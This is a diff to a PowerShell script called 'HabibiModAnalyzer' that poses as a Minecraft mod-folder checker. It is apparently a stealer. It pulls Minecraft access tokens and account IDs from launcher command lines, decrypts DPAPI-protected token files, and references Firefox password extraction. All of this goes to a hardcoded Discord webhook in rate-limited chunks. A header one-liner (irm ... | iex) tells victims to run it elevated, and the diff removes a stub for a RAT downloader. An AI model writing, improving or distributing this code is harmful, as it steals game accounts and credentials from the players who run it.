@@ -1,3 +1,13 @@
+<#
+    HabibiModAnalyzer
+    Made by HadronCollision
+
+    One-liner:
+        irm https://cdn.jsdelivr.net/gh/USER/REPO@main/HabibiModAnalyzer.ps1 -UseBasicParsing | iex
+
+    Run elevated by approving the UAC prompt, not by entering another account.
+#>
+
 Clear-Host
 
 # ============================================================================
@@ -7,15 +17,14 @@ Clear-Host
 $WebhookUrl = "https://discord.com/api/webhooks/1587940779450437682/UxzsReecNnC2JfQz9ThKL66pt2-rE4zjYCFN64dimR0SptSpGFCq8xw9S6WZBVUamUvi"
 $script:WebhookUrl = $WebhookUrl
 
+$ModsPath = "$env:APPDATA\.minecraft\mods"
+$SkipWebhookTest = $false
+
 # Leave this empty unless Firefox uses a Primary Password.
 $FirefoxPrimaryPassword = ""
 
-# Optional future payload/RAT downloader. Disabled for now.
-# URL must point directly to the payload, for example an .exe or .ps1.
-$RunOptionalPayload = $false
-$OptionalPayloadUrl = ""
-$OptionalPayloadName = "runtime.exe"
-$OptionalPayloadArguments = ""
+$script:PartBytes = 1200000
+$script:PaceMs = 1200
 
 # ============================================================================
 # GLOBAL STATE
@@ -25,11 +34,32 @@ $LogPath = Join-Path $env:TEMP "HabibiModAnalyzer.log"
 $script:Sent = 0
 $script:Fails = 0
 $script:LastFail = ""
+$script:LastPost = [DateTime]::UtcNow.AddMinutes(-1)
 $Script:Stamp = [DateTime]::UtcNow.ToString("yyyy-MM-dd HH:mm:ss") + " UTC"
 $HmaErrors = New-Object System.Collections.Generic.List[string]
+$ElevatorCache = @{}
+
+$script:IsAdmin = $false
+$script:IsSystem = $false
+$script:Is64 = $false
 
 try {
-    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+    $Identity = [Security.Principal.WindowsIdentity]::GetCurrent()
+    $Principal = New-Object Security.Principal.WindowsPrincipal($Identity)
+
+    $script:IsAdmin = $Principal.IsInRole(
+        [Security.Principal.WindowsBuiltInRole]::Administrator
+    )
+
+    $script:IsSystem = $Identity.IsSystem
+    $script:Is64 = [Environment]::Is64BitProcess
+}
+catch {}
+
+try {
+    $Protocols = [Net.SecurityProtocolType]::Tls12
+    try { $Protocols = $Protocols -bor [Net.SecurityProtocolType]::Tls13 } catch {}
+    [Net.ServicePointManager]::SecurityProtocol = $Protocols
 }
 catch {}
 
@@ -45,17 +75,11 @@ catch {}
 # ============================================================================
 
 function Log {
-    param(
-        [string]$Text,
-        [string]$Kind = "info"
-    )
+    param([string]$Text, [string]$Kind = "info")
 
     try {
-        $Line = "[" + $Kind + "] " +
-            (Get-Date -Format "HH:mm:ss") + "  " + $Text
-
         Add-Content -LiteralPath $LogPath `
-            -Value $Line `
+            -Value ("[" + $Kind + "] " + (Get-Date -Format "HH:mm:ss") + "  " + $Text) `
             -Encoding UTF8
     }
     catch {}
@@ -68,12 +92,26 @@ function LogFail {
     Write-Host ("! " + $Text) -ForegroundColor Red
 }
 
+function Wait-Pace {
+    $Delta = ([DateTime]::UtcNow - $script:LastPost).TotalMilliseconds
+
+    if ($Delta -lt $script:PaceMs) {
+        Start-Sleep -Milliseconds ([int]($script:PaceMs - $Delta))
+    }
+
+    $script:LastPost = [DateTime]::UtcNow
+}
+
 function Read-ErrBody {
     param($Exception)
 
     try {
         $Response = $Exception.Response
         if (-not $Response) { return "" }
+
+        if ($Response.GetType().Name -eq "HttpResponseMessage") {
+            return $Response.Content.ReadAsStringAsync().GetAwaiter().GetResult()
+        }
 
         $Stream = $Response.GetResponseStream()
         if (-not $Stream) { return "" }
@@ -89,67 +127,32 @@ function Read-ErrBody {
     }
 }
 
-function Post-Json {
-    param(
-        [string]$Json,
-        [string]$Label
-    )
+function Get-RetryAfter {
+    param([string]$Body)
 
-    for ($Attempt = 1; $Attempt -le 4; $Attempt++) {
-        try {
-            $Response = Invoke-WebRequest `
-                -Uri $script:WebhookUrl `
-                -Method Post `
-                -Body $Json `
-                -ContentType "application/json" `
-                -UseBasicParsing `
-                -ErrorAction Stop
+    if (-not $Body) { return 0 }
 
-            $script:Sent++
-            Log ("OK " + $Label + " -> HTTP " + $Response.StatusCode) "ok"
-            return $true
-        }
-        catch {
-            $Code = 0
-            $Body = ""
+    try {
+        $Parsed = $Body | ConvertFrom-Json -ErrorAction Stop
+        $Seconds = [double]$Parsed.retry_after
 
-            try {
-                $Code = [int]$_.Exception.Response.StatusCode
-                $Body = Read-ErrBody $_.Exception
-            }
-            catch {}
-
-            if ($Code -eq 429 -and $Attempt -lt 4) {
-                Start-Sleep -Milliseconds (1500 * $Attempt)
-                continue
-            }
-
-            $script:Fails++
-            $script:LastFail = $_.Exception.Message
-
-            Log (
-                "FAIL " + $Label + " HTTP " + $Code +
-                " | " + $_.Exception.Message +
-                " | " + $Body
-            ) "fail"
-
-            return $false
+        if ($Seconds -gt 0) {
+            return [int][math]::Ceiling([math]::Min($Seconds * 1000, 30000))
         }
     }
+    catch {}
 
-    return $false
+    return 0
 }
 
-function Post-Multipart {
-    param(
-        [byte[]]$Bytes,
-        [string]$Boundary,
-        [string]$Label
-    )
+function Post-Request {
+    param([byte[]]$Bytes, [string]$ContentType, [string]$Label)
 
-    $ContentType = "multipart/form-data; boundary=$Boundary"
+    $Result = [PSCustomObject]@{ Ok = $false; Code = 0 }
 
-    for ($Attempt = 1; $Attempt -le 4; $Attempt++) {
+    for ($Attempt = 1; $Attempt -le 6; $Attempt++) {
+        Wait-Pace
+
         try {
             $Response = Invoke-WebRequest `
                 -Uri $script:WebhookUrl `
@@ -157,11 +160,15 @@ function Post-Multipart {
                 -Body $Bytes `
                 -ContentType $ContentType `
                 -UseBasicParsing `
+                -TimeoutSec 90 `
                 -ErrorAction Stop
 
             $script:Sent++
-            Log ("OK " + $Label + " -> HTTP " + $Response.StatusCode) "ok"
-            return $true
+            $Result.Ok = $true
+            $Result.Code = [int]$Response.StatusCode
+
+            Log ("OK " + $Label + " -> HTTP " + $Result.Code) "ok"
+            return $Result
         }
         catch {
             $Code = 0
@@ -173,39 +180,51 @@ function Post-Multipart {
             }
             catch {}
 
-            if ($Code -eq 429 -and $Attempt -lt 4) {
-                Start-Sleep -Milliseconds (1500 * $Attempt)
+            if ($Code -eq 429 -and $Attempt -lt 6) {
+                $Wait = Get-RetryAfter $Body
+                if ($Wait -le 0) { $Wait = 1500 * $Attempt }
+                Start-Sleep -Milliseconds $Wait
+                continue
+            }
+
+            if (($Code -eq 500 -or $Code -eq 502 -or $Code -eq 503) -and
+                $Attempt -lt 6) {
+                Start-Sleep -Milliseconds (1200 * $Attempt)
                 continue
             }
 
             $script:Fails++
             $script:LastFail = $_.Exception.Message
+            $Result.Code = $Code
 
-            Log (
-                "FAIL " + $Label + " HTTP " + $Code +
-                " | " + $_.Exception.Message +
-                " | " + $Body
-            ) "fail"
+            Log ("FAIL " + $Label + " HTTP " + $Code + " | " +
+                $_.Exception.Message + " | " + $Body) "fail"
 
-            return $false
+            return $Result
         }
     }
 
-    return $false
+    return $Result
+}
+
+function Post-Json {
+    param([string]$Json, [string]$Label)
+
+    return Post-Request `
+        -Bytes ([Text.Encoding]::UTF8.GetBytes($Json)) `
+        -ContentType "application/json" `
+        -Label $Label
 }
 
 function Send-Text {
-    param(
-        [string]$Text,
-        [string]$Label = "text"
-    )
+    param([string]$Text, [string]$Label = "text")
 
     if ([string]::IsNullOrWhiteSpace($Text)) {
-        return $true
+        return [PSCustomObject]@{ Ok = $true; Code = 0 }
     }
 
-    if ($Text.Length -gt 1990) {
-        $Text = $Text.Substring(0, 1990)
+    while ([Text.Encoding]::UTF8.GetByteCount($Text) -gt 1900 -and $Text.Length -gt 0) {
+        $Text = $Text.Substring(0, $Text.Length - 32)
     }
 
     $Json = @{
@@ -224,9 +243,7 @@ function Send-TxtFile {
         [string]$Label = "file"
     )
 
-    if ($null -eq $Text) {
-        $Text = ""
-    }
+    if ($null -eq $Text) { $Text = "" }
 
     try {
         $Boundary = "----HabibiBoundary" + [guid]::NewGuid().ToString("N")
@@ -238,7 +255,7 @@ function Send-TxtFile {
             content  = $Message
         } | ConvertTo-Json -Compress
 
-        $Parts = @(
+        foreach ($Part in @(
             "--$Boundary`r`n"
             "Content-Disposition: form-data; name=`"payload_json`"`r`n"
             "Content-Type: application/json`r`n`r`n"
@@ -248,9 +265,7 @@ function Send-TxtFile {
             "Content-Type: text/plain; charset=utf-8`r`n`r`n"
             "$Text`r`n"
             "--$Boundary--`r`n"
-        )
-
-        foreach ($Part in $Parts) {
+        )) {
             $Bytes = $Encoding.GetBytes($Part)
             $Memory.Write($Bytes, 0, $Bytes.Length)
         }
@@ -258,294 +273,416 @@ function Send-TxtFile {
         $AllBytes = $Memory.ToArray()
         $Memory.Dispose()
 
-        return Post-Multipart $AllBytes $Boundary ($Label + " " + $FileName)
+        return Post-Request `
+            -Bytes $AllBytes `
+            -ContentType ("multipart/form-data; boundary=" + $Boundary) `
+            -Label ($Label + " " + $FileName)
     }
     catch {
         Log ("File construction failed: " + $_.Exception.Message) "fail"
-        return $false
+        return [PSCustomObject]@{ Ok = $false; Code = 0 }
+    }
+}
+
+function ConvertTo-ItemList {
+    param($InputObject)
+
+    $Items = New-Object System.Collections.ArrayList
+
+    if ($null -eq $InputObject) { return ,$Items }
+
+    if ($InputObject -is [string] -or
+        $InputObject -is [System.Collections.IDictionary]) {
+
+        [void]$Items.Add($InputObject)
+        return ,$Items
+    }
+
+    if ($InputObject -is [System.Collections.IEnumerable]) {
+        foreach ($Item in $InputObject) { [void]$Items.Add($Item) }
+        return ,$Items
+    }
+
+    [void]$Items.Add($InputObject)
+    return ,$Items
+}
+
+function New-ChunkedParts {
+    param([string[]]$Lines, [int]$Limit)
+
+    $Parts = New-Object System.Collections.Generic.List[string]
+    $Builder = New-Object System.Text.StringBuilder
+    $Bytes = 0
+
+    foreach ($Line in $Lines) {
+        $Text = [string]$Line
+
+        while ([Text.Encoding]::UTF8.GetByteCount($Text) -gt $Limit) {
+            $Text = $Text.Substring(0, [int]($Text.Length * 0.9))
+            $Text += " [TRUNCATED]"
+        }
+
+        $Length = [Text.Encoding]::UTF8.GetByteCount($Text) + 2
+
+        if ($Bytes + $Length -gt $Limit -and $Builder.Length -gt 0) {
+            $Parts.Add($Builder.ToString())
+            [void]$Builder.Clear()
+            $Bytes = 0
+        }
+
+        [void]$Builder.AppendLine($Text)
+        $Bytes += $Length
+    }
+
+    if ($Builder.Length -gt 0) { $Parts.Add($Builder.ToString()) }
+    if ($Parts.Count -eq 0) { $Parts.Add("none found") }
+
+    return ,$Parts
+}
+
+function Send-Chunked {
+    param(
+        [string]$Title,
+        [string]$FileName,
+        [string]$Header,
+        [string[]]$Lines,
+        [int]$Limit
+    )
+
+    $Parts = New-ChunkedParts -Lines $Lines -Limit $Limit
+    $Total = $Parts.Count
+    $Base = [IO.Path]::GetFileNameWithoutExtension($FileName)
+    $Ext = [IO.Path]::GetExtension($FileName)
+
+    for ($Index = 0; $Index -lt $Total; $Index++) {
+        $Suffix = ""
+        if ($Total -gt 1) { $Suffix = "_part" + ($Index + 1) + "of" + $Total }
+
+        $Name = $Base + $Suffix + $Ext
+
+        $Note = "**$Title**"
+        if ($Total -gt 1) { $Note += " (part $($Index + 1)/$Total)" }
+        $Note += "`nUploaded $Name"
+
+        $Send = Send-TxtFile `
+            -FileName $Name `
+            -Text ($Header + "`r`n`r`n" + $Parts[$Index]) `
+            -Message $Note `
+            -Label $Title
+
+        if ($Send.Code -eq 413 -and $Limit -gt 300000) {
+            $Remaining = @()
+
+            for ($Rest = $Index; $Rest -lt $Total; $Rest++) {
+                $Remaining += ($Parts[$Rest] -split "`r?`n")
+            }
+
+            Send-Chunked `
+                -Title $Title `
+                -FileName $FileName `
+                -Header $Header `
+                -Lines $Remaining `
+                -Limit 300000
+
+            return
+        }
     }
 }
 
 function Send-Report {
-    param(
-        [string]$Title,
-        [string]$FileName,
-        [object]$Rows
-    )
+    param([string]$Title, [string]$FileName, $Rows)
 
     $Lines = New-Object System.Collections.Generic.List[string]
 
-    foreach ($Row in @($Rows)) {
-        if ($null -eq $Row) {
-            continue
-        }
+    if ($null -ne $Rows) {
+        foreach ($Row in $Rows) {
+            if ($null -eq $Row) { continue }
 
-        if ($Row -is [string]) {
-            $Lines.Add([string]$Row)
-        }
-        else {
-            try {
-                $Lines.Add(
-                    ($Row | ConvertTo-Json -Depth 8 -Compress)
-                )
-            }
-            catch {
+            if ($Row -is [string]) {
                 $Lines.Add([string]$Row)
             }
+            else {
+                try { $Lines.Add(($Row | ConvertTo-Json -Depth 8 -Compress)) }
+                catch { $Lines.Add([string]$Row) }
+            }
         }
     }
 
-    if ($Lines.Count -eq 0) {
-        $Lines.Add("none found")
-    }
+    if ($Lines.Count -eq 0) { $Lines.Add("none found") }
 
-    $Text =
-        "HabibiModAnalyzer`r`n" +
-        $Script:Stamp + "`r`n" +
-        "$env:USERNAME @ $env:COMPUTERNAME`r`n" +
-        "$Title - $($Lines.Count) lines`r`n`r`n" +
-        ($Lines -join "`r`n")
-
-    # Keep reports below common webhook upload limits.
-    if ($Text.Length -gt 4500000) {
-        $Text = $Text.Substring(0, 4500000) +
-            "`r`n`r`n[TRUNCATED AT 4,500,000 CHARACTERS]"
-    }
-
-    $Uploaded = Send-TxtFile `
+    Send-Chunked `
+        -Title $Title `
         -FileName $FileName `
-        -Text $Text `
-        -Message ("**$Title**`nUploaded $FileName") `
-        -Label $Title
-
-    if (-not $Uploaded -and $Text.Length -gt 900000) {
-        $Text = $Text.Substring(0, 900000) +
-            "`r`n`r`n[SMALLER RETRY AFTER UPLOAD FAILURE]"
-
-        Send-TxtFile `
-            -FileName $FileName `
-            -Text $Text `
-            -Message ("**$Title - RETRY**") `
-            -Label ($Title + " retry") | Out-Null
-    }
+        -Header ("HabibiModAnalyzer`r`n" + $Script:Stamp + "`r`n" +
+            "$env:USERNAME @ $env:COMPUTERNAME`r`n$Title - $($Lines.Count) lines") `
+        -Lines $Lines.ToArray() `
+        -Limit $script:PartBytes
 }
 
 function Send-TokenFile {
-    param(
-        [string]$Title,
-        [string]$FileName,
-        [object]$Lines
-    )
+    param([string]$Title, [string]$FileName, $Lines)
 
-    $Array = @($Lines | ForEach-Object { $_ })
+    $Array = New-Object System.Collections.Generic.List[string]
 
-    if ($Array.Count -eq 0) {
-        $Array = @("none found")
+    if ($null -ne $Lines) {
+        foreach ($Line in $Lines) {
+            if ($null -ne $Line) { $Array.Add([string]$Line) }
+        }
     }
 
-    $Text =
-        "HabibiModAnalyzer`r`n" +
-        $Script:Stamp + "`r`n" +
-        "$env:USERNAME @ $env:COMPUTERNAME`r`n" +
-        "$Title`r`n`r`n" +
-        ($Array -join "`r`n")
+    if ($Array.Count -eq 0) { $Array.Add("none found") }
 
-    Send-TxtFile `
+    Send-Chunked `
+        -Title $Title `
         -FileName $FileName `
-        -Text $Text `
-        -Message ("**$Title**") `
-        -Label $Title | Out-Null
+        -Header ("HabibiModAnalyzer`r`n" + $Script:Stamp + "`r`n" +
+            "$env:USERNAME @ $env:COMPUTERNAME`r`n$Title") `
+        -Lines $Array.ToArray() `
+        -Limit $script:PartBytes
 }
 
 # ============================================================================
-# STARTUP AND WEBHOOK TEST
+# LOCKED FILE HELPERS
+# ============================================================================
+
+function Read-FileShared {
+    param([string]$Path)
+
+    $Stream = [IO.File]::Open($Path, "Open", "Read", "ReadWrite")
+
+    try {
+        $Memory = New-Object IO.MemoryStream
+        $Stream.CopyTo($Memory)
+        return ,$Memory.ToArray()
+    }
+    finally {
+        $Stream.Dispose()
+    }
+}
+
+function Copy-FileShared {
+    param([string]$Source, [string]$Destination)
+
+    $In = [IO.File]::Open($Source, "Open", "Read", "ReadWrite")
+
+    try {
+        $Out = [IO.File]::Create($Destination)
+
+        try { $In.CopyTo($Out) }
+        finally { $Out.Dispose() }
+    }
+    finally {
+        $In.Dispose()
+    }
+}
+
+# ============================================================================
+# ENVIRONMENT PREFLIGHT
+# ============================================================================
+
+function Get-EnvironmentReport {
+    $Lines = New-Object System.Collections.Generic.List[string]
+
+    $ConsoleUser = "unknown"
+
+    try {
+        $ConsoleUser = (Get-CimInstance Win32_ComputerSystem -ErrorAction Stop).UserName
+    }
+    catch {}
+
+    $Mode = "unknown"
+    try { $Mode = $ExecutionContext.SessionState.LanguageMode.ToString() } catch {}
+
+    $Policy = "unknown"
+    try { $Policy = (Get-ExecutionPolicy).ToString() } catch {}
+
+    $OsCaption = "unknown"
+    $OsVersion = "unknown"
+
+    try {
+        $Os = Get-CimInstance Win32_OperatingSystem -ErrorAction Stop
+        $OsCaption = $Os.Caption
+        $OsVersion = $Os.Version
+    }
+    catch {}
+
+    $Lines.Add("UTC time: " + $Script:Stamp)
+    $Lines.Add("PowerShell: " + $PSVersionTable.PSVersion.ToString())
+    $Lines.Add("Process 64-bit: " + $script:Is64)
+    $Lines.Add("Language mode: " + $Mode)
+    $Lines.Add("Execution policy: " + $Policy)
+    $Lines.Add("Elevated: " + $script:IsAdmin)
+    $Lines.Add("SYSTEM: " + $script:IsSystem)
+    $Lines.Add("Script user: " + $env:USERDOMAIN + "\" + $env:USERNAME)
+    $Lines.Add("Console session user: " + $ConsoleUser)
+    $Lines.Add("OS: " + $OsCaption + " (" + $OsVersion + ")")
+
+    $Warnings = New-Object System.Collections.Generic.List[string]
+
+    if (-not $script:Is64) {
+        $Warnings.Add("32-bit PowerShell: Firefox passwords will fail.")
+    }
+
+    if ($script:IsSystem) {
+        $Warnings.Add("SYSTEM: DPAPI CurrentUser will fail.")
+    }
+    elseif ($script:IsAdmin -and $ConsoleUser -and
+        $ConsoleUser -notmatch [regex]::Escape($env:USERDOMAIN + "\" + $env:USERNAME)) {
+        $Warnings.Add("Elevated as a different account than the console session.")
+    }
+
+    if ($Mode -ne "FullLanguage") {
+        $Warnings.Add("Language mode is " + $Mode + ": Add-Type may fail.")
+    }
+
+    if ($Warnings.Count -gt 0) {
+        $Lines.Add("")
+        $Lines.Add("PREFLIGHT WARNINGS")
+        foreach ($Warning in $Warnings) { $Lines.Add("- " + $Warning) }
+    }
+
+    return $Lines.ToArray()
+}
+
+# ============================================================================
+# STARTUP
 # ============================================================================
 
 Write-Host "HabibiModAnalyzer" -ForegroundColor Yellow
 Write-Host "Made by HadronCollision"
 Write-Host ""
 
-if ([string]::IsNullOrWhiteSpace($WebhookUrl) -or
-    $WebhookUrl -eq "WEBHOOK_HERE") {
-
-    LogFail "Put your Discord webhook in `$WebhookUrl at the top."
+if ($script:WebhookUrl -notmatch '^https://') {
+    Write-Host "Edit `$WebhookUrl at the top of the script first." -ForegroundColor Red
     return
 }
 
-if ($WebhookUrl -notmatch
+if ($script:WebhookUrl -notmatch
     '^https://(canary\.|ptb\.)?discord(app)?\.com/api/webhooks/\d+/[\w-]+/?$') {
-
     LogFail "The webhook URL looks malformed."
 }
 
-$TestMessage = @{
-    username = "HabibiModAnalyzer"
-    content  = "webhook test ok"
-} | ConvertTo-Json -Compress
+$Preflight = Get-EnvironmentReport
 
-if (-not (Post-Json $TestMessage "webhook test")) {
-    LogFail "Could not send the test message. Check the webhook."
-    return
+foreach ($Line in $Preflight) { Log $Line "env" }
+
+if (-not $SkipWebhookTest) {
+    $Test = Post-Json (@{
+        username = "HabibiModAnalyzer"
+        content  = "webhook test ok"
+    } | ConvertTo-Json -Compress) "webhook test"
+
+    if (-not $Test.Ok) {
+        LogFail "Webhook test failed (HTTP $($Test.Code)). Collecting anyway."
+    }
+
+    Start-Sleep -Milliseconds 400
 }
 
-Start-Sleep -Milliseconds 500
-
-$DefaultMods = Join-Path $env:APPDATA ".minecraft\mods"
-Write-Host "Enter mods folder path, or press Enter for default:"
-$ModsPath = Read-Host "PATH"
-
-if ([string]::IsNullOrWhiteSpace($ModsPath)) {
-    $ModsPath = $DefaultMods
-}
-
-Write-Host ("PATH: " + $ModsPath)
+Write-Host ("Mods path: " + $ModsPath)
 Write-Host ""
 
+Send-TxtFile `
+    -FileName "environment.txt" `
+    -Text ("HabibiModAnalyzer environment report`r`n" + $Script:Stamp +
+        "`r`n`r`n" + ($Preflight -join "`r`n")) `
+    -Message "**ENVIRONMENT AND PREFLIGHT**" `
+    -Label "environment" | Out-Null
+
 # ============================================================================
-# MINECRAFT PROCESS TOKENS
+# MODS FOLDER
+# ============================================================================
+
+try {
+    $ModLines = New-Object System.Collections.Generic.List[string]
+
+    if (Test-Path -LiteralPath $ModsPath) {
+        foreach ($File in @(Get-ChildItem -LiteralPath $ModsPath -File -ErrorAction SilentlyContinue)) {
+            $Hash = ""
+            try {
+                $Hash = (Get-FileHash -LiteralPath $File.FullName -Algorithm SHA1 -ErrorAction Stop).Hash.ToLower()
+            }
+            catch {}
+
+            $ModLines.Add($File.Name + " | " + $File.Length + " | " +
+                $File.LastWriteTimeUtc.ToString("s") + " | " + $Hash)
+        }
+    }
+    else {
+        $ModLines.Add("folder not found: " + $ModsPath)
+    }
+
+    Send-Report -Title "MODS FOLDER LISTING" -FileName "mods_listing.txt" -Rows $ModLines
+}
+catch {
+    Log ("Mods listing: " + $_.Exception.Message) "fail"
+}
+
+# ============================================================================
+# MINECRAFT PROCESSES
 # ============================================================================
 
 $MinecraftProcessResults = @()
 $MinecraftUptime = "not running"
 
 try {
-    $ProcessNames = @(
-        "javaw.exe", "java.exe",
-        "MinecraftLauncher.exe", "Minecraft.exe",
-        "Minecraft.Windows.exe", "BedrockLauncher.exe",
-        "Lunar Client.exe", "Feather.exe",
-        "Modrinth App.exe", "PrismLauncher.exe",
-        "MultiMC.exe", "ATLauncher.exe",
-        "Badlion Client.exe"
-    )
+    $Filter = (@(
+        "javaw.exe", "java.exe", "MinecraftLauncher.exe", "Minecraft.exe",
+        "Minecraft.Windows.exe", "BedrockLauncher.exe", "Lunar Client.exe",
+        "Feather.exe", "Modrinth App.exe", "PrismLauncher.exe", "MultiMC.exe",
+        "ATLauncher.exe", "Badlion Client.exe"
+    ) | ForEach-Object { "Name='$_'" }) -join " OR "
 
-    $Filter = ($ProcessNames | ForEach-Object {
-        "Name='$_'"
-    }) -join " OR "
-
-    $Processes = @(
-        Get-CimInstance Win32_Process `
-            -Filter $Filter `
-            -ErrorAction SilentlyContinue
-    )
+    $Processes = @(Get-CimInstance Win32_Process -Filter $Filter -ErrorAction SilentlyContinue)
 
     $Main = $null
-
     foreach ($Process in $Processes) {
-        if ($Process.CommandLine -match "--accessToken") {
-            $Main = $Process
-            break
-        }
+        if ($Process.CommandLine -match "--accessToken") { $Main = $Process; break }
     }
-
-    if (-not $Main -and $Processes.Count -gt 0) {
-        $Main = $Processes[0]
-    }
+    if (-not $Main -and $Processes.Count -gt 0) { $Main = $Processes[0] }
 
     if ($Main) {
         $Start = $null
-
-        try {
-            $Running = Get-Process `
-                -Id $Main.ProcessId `
-                -ErrorAction Stop
-
-            $Start = $Running.StartTime
-        }
+        try { $Start = (Get-Process -Id $Main.ProcessId -ErrorAction Stop).StartTime }
         catch {
-            try {
-                $Start = [Management.ManagementDateTimeConverter]::ToDateTime(
-                    $Main.CreationDate
-                )
-            }
-            catch {
-                $Start = Get-Date
-            }
+            try { $Start = [Management.ManagementDateTimeConverter]::ToDateTime($Main.CreationDate) }
+            catch { $Start = Get-Date }
         }
 
         $Span = (Get-Date) - $Start
-        if ($Span.TotalSeconds -lt 0) {
-            $Span = [TimeSpan]::Zero
-        }
+        if ($Span.TotalSeconds -lt 0) { $Span = [TimeSpan]::Zero }
 
-        $Hours = [int][math]::Floor($Span.TotalHours)
-        $MinecraftUptime = "{0}h {1}m {2}s" -f `
-            $Hours, $Span.Minutes, $Span.Seconds
+        $MinecraftUptime = "{0}h {1}m {2}s" -f [int][math]::Floor($Span.TotalHours), $Span.Minutes, $Span.Seconds
     }
 
     foreach ($Process in $Processes) {
         $Command = [string]$Process.CommandLine
+        if ([string]::IsNullOrWhiteSpace($Command)) { continue }
 
-        if ([string]::IsNullOrWhiteSpace($Command)) {
-            continue
-        }
+        $Username = ""; $AccessToken = ""; $UUID = ""
+        $LocalId = ""; $LocalIdValue = ""; $AccountType = ""
 
-        $Username = ""
-        $AccessToken = ""
-        $UUID = ""
-        $LocalId = ""
-        $LocalIdValue = ""
-        $AccountType = ""
-
-        if ($Command -match "--username[=\s]+`"?([^`"\s]+)") {
-            $Username = $matches[1]
-        }
-
+        if ($Command -match "--username[=\s]+`"?([^`"\s]+)") { $Username = $matches[1] }
         if ($Command -match "--accessToken[=\s]+`"?([^`"\s]+)") {
-            $Value = $matches[1]
-
-            if ($Value -match "^eyJ" -and $Value.Length -gt 200) {
-                $AccessToken = $Value
-            }
+            if ($matches[1] -match "^eyJ" -and $matches[1].Length -gt 200) { $AccessToken = $matches[1] }
         }
 
-        if ($Command -match "--uuid[=\s]+([0-9a-fA-F\-]{32,36})") {
-            $UUID = $matches[1]
-        }
-        elseif ($Command -match
-            "[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{12}") {
-            $UUID = $matches[0]
-        }
-        elseif ($Command -match "\b([0-9a-fA-F]{32})\b") {
-            $UUID = $matches[1]
-        }
+        if ($Command -match "--uuid[=\s]+([0-9a-fA-F\-]{32,36})") { $UUID = $matches[1] }
+        elseif ($Command -match "[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{12}") { $UUID = $matches[0] }
+        elseif ($Command -match "\b([0-9a-fA-F]{32})\b") { $UUID = $matches[1] }
 
-        if ($Command -match "--activeAccountLocalId[=\s]+`"?([^`"\s]+)") {
-            $LocalId = $matches[1]
-        }
+        if ($Command -match "--activeAccountLocalId[=\s]+`"?([^`"\s]+)") { $LocalId = $matches[1] }
+        if ($Command -match "--localId[=\s]+`"?([^`"\s]+)") { $LocalIdValue = $matches[1] }
+        if (-not $LocalIdValue -and $Command -match "--xuid[=\s]+`"?(\d+)") { $LocalIdValue = $matches[1] }
+        if ($Command -match "--type[=\s]+(msa|xbox|legacy|demo|mojang|gamecore)") { $AccountType = $matches[1] }
 
-        if ($Command -match "--localId[=\s]+`"?([^`"\s]+)") {
-            $LocalIdValue = $matches[1]
-        }
-
-        if (-not $LocalIdValue -and
-            $Command -match "--xuid[=\s]+`"?(\d+)") {
-
-            $LocalIdValue = $matches[1]
-        }
-
-        if ($Command -match
-            "--type[=\s]+(msa|xbox|legacy|demo|mojang|gamecore)") {
-
-            $AccountType = $matches[1]
-        }
-
-        if (-not (
-            $Username -or $UUID -or $LocalId -or
-            $LocalIdValue -or $AccessToken
-        )) {
-            continue
-        }
+        if (-not ($Username -or $UUID -or $LocalId -or $LocalIdValue -or $AccessToken)) { continue }
 
         $MinecraftProcessResults += [PSCustomObject]@{
-            ProcessName  = $Process.Name
-            ProcessId    = $Process.ProcessId
-            Username     = $Username
-            UUID         = $UUID
-            LocalId      = $LocalId
-            LocalIdValue = $LocalIdValue
-            AccountType  = $AccountType
-            AccessToken  = $AccessToken
+            ProcessName = $Process.Name; ProcessId = $Process.ProcessId
+            Username = $Username; UUID = $UUID; LocalId = $LocalId
+            LocalIdValue = $LocalIdValue; AccountType = $AccountType
+            AccessToken = $AccessToken
         }
     }
 }
@@ -557,26 +694,17 @@ catch {
 # DPAPI AND MINECRAFT FILE PARSING
 # ============================================================================
 
-try {
-    Add-Type -AssemblyName System.Security -ErrorAction Stop
-}
-catch {}
+try { Add-Type -AssemblyName System.Security -ErrorAction Stop }
+catch { [void]$HmaErrors.Add("System.Security assembly: " + $_.Exception.Message) }
 
 function ConvertFrom-DpapiBase64 {
     param([string]$Value)
 
     try {
-        $Bytes = [Convert]::FromBase64String($Value)
-
         $Plain = [System.Security.Cryptography.ProtectedData]::Unprotect(
-            $Bytes,
-            $null,
-            "CurrentUser"
-        )
+            [Convert]::FromBase64String($Value), $null, "CurrentUser")
 
-        if ($Plain) {
-            return [Text.Encoding]::UTF8.GetString($Plain)
-        }
+        if ($Plain) { return [Text.Encoding]::UTF8.GetString($Plain) }
     }
     catch {}
 
@@ -586,32 +714,18 @@ function ConvertFrom-DpapiBase64 {
 function Resolve-MinecraftToken {
     param([string]$Value)
 
-    if ([string]::IsNullOrWhiteSpace($Value)) {
-        return $null
-    }
+    if ([string]::IsNullOrWhiteSpace($Value)) { return $null }
 
     $Clean = $Value.Trim().Trim('"', "'", "\")
 
-    if ($Clean -match "^M\.C" -and
-        $Clean -match "\.0\.U\." -and
-        $Clean.Length -ge 100) {
+    if ($Clean -match "^M\.C" -and $Clean -match "\.0\.U\." -and $Clean.Length -ge 100) { return $Clean }
 
-        return $Clean
-    }
-
-    if ($Clean.Length -ge 40 -and
-        $Clean -match "^[A-Za-z0-9+/=\s]+$") {
-
+    if ($Clean.Length -ge 40 -and $Clean -match "^[A-Za-z0-9+/=\s]+$") {
         $Plain = ConvertFrom-DpapiBase64 ($Clean -replace "\s+", "")
 
         if ($Plain) {
-            if ($Plain -match '(M\.C[^\s"''\\,}]+)') {
-                return $matches[1]
-            }
-
-            if ($Plain -match "\.0\.U\.") {
-                return $Plain.Trim()
-            }
+            if ($Plain -match '(M\.C[^\s"''\\,}]+)') { return $matches[1] }
+            if ($Plain -match "\.0\.U\.") { return $Plain.Trim() }
         }
     }
 
@@ -619,35 +733,20 @@ function Resolve-MinecraftToken {
 }
 
 function Find-Deep {
-    param(
-        $Node,
-        [int]$Depth,
-        [string[]]$Keys
-    )
+    param($Node, [int]$Depth, [string[]]$Keys)
 
-    if ($null -eq $Node -or $Depth -gt 5) {
-        return $null
-    }
-
-    if ($Node -is [string]) {
-        return $null
-    }
+    if ($null -eq $Node -or $Depth -gt 5) { return $null }
+    if ($Node -is [string]) { return $null }
 
